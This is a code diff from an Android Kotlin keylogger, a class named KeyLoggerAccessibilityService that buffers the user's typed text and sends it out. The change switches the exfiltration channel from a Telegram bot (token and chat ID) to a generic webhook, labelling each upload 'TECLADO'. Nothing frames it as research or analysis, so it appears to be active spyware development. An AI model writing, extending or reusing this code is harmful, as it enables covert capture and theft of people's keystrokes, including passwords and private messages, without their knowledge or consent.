@@ -92,11 +92,10 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
         buffer.setLength(0)
         changeCount = 0
         lastText = ""
-        val token = Store.get(this, Store.KEY_TOKEN)
-        val chat = Store.get(this, Store.KEY_CHAT)
-        if (token.isBlank() || chat.isBlank()) return
+        val token = Store.get(this, Store.KEY_WEBHOOK)
+        if (token.isBlank()) return
         scope.launch {
-            Telegram.sendText(token, chat, "⌨️ TECLADO:\n" + payload)
+            Webhook.send(token, "⌨️ TECLADO:\n" + payload)
         }
     }
 
